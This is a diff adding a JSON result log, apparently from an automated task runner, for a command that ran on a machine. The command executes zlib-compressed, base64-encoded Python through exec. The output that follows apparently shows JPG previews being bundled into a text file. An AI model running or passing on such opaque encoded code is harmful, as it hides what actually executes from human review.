@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261204-fr-001",
+  "replyTo": "task-20261204-fr-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-04T13:26:46.742918+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eJytlF1r2zAUhu/9K4RuatNY8VeyJqthkJYNWkpJ242SFOOPk0StLQlJThrYj9+Jk25tYBeD+cI2Oue876OjYzu8UVJbYtpCaVmCMc704YakRFNKneal4pr4ivRto/pKw5rDxjiLRaNgSfwt8Wu5rGENNQGtJaYaQ0IWEJ+TvpbS9n/k4uttX7ZWtdb0N8ssCqJhGAVJFkaDUZxkn4IqSmLWqIT4C503YMZrEhJ/vSCmzGtI42Ew9sOPBP1VnCW8WWbhmlfsWS3/E1IcDaJBVlYjgOJfkWr7mjVGd1wdUm2QJT/KctTWrqSIiU/Oz09uH0+cwwEUuYFh4iBWOntyFgguCBfEpcdbpT16bEW9sUPwUin96EZPRRco0r08K4YJiFJW4EoFwlU9qgvqMQ155Xoeq6CLeV0RorBcYVrlilP6k54W+3WlubCu6JEaFQrPczqpI+eiFVUNzL5a5N2gxUZzCy6dC8qeJRcuqmPp7aOzKYlfkr9VO7sxrAA7b1auKTVXtkcsb2DXqPAsOOxc48T+GWGmW+HOKJaguc9pT9PJeP5gQJu5yrdNLuYMg3NeZVBFg0E42uVJvN1ZzUv7TRp7BdvJCsoXLpapkG/xiRQCSnt/AIgCXNsN1ZdwlLBRzJIzhnNNe2SP+oQvtuIifcd2cfn95uH6ukfKXNlWQ7afxPRet4Bbg9ffrweTw/N98+l0gh4azw0VuvP0Ph9CmqEjps/GcRAET/sqviDdOn4R4zeJu/uLy+m0k9lHZv4wCMZYsWs1/gQ85xdS1VBJ')).decode())\nRC 0\ntotal 80\ndrwxr-xr-x  2 root root  4096 Dec  4 13:26 .\ndrwxrwxrwt 16 root root 36864 Dec  4 13:26 ..\n-rw-r--r--  1 root root 13959 Dec  4 13:26 h3_4img_1vid.jpg\n-rw-r--r--  1 root root 16462 Dec  4 13:26 ltx_msr_4img.jpg\nh3_4img_1vid.jpg 18612\nltx_msr_4img.jpg 21952\n40599 /tmp/previews/bundle.txt\n\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261204-165646.log",
+    "duration_ms": 4117,
+    "success": true
+  }
+}
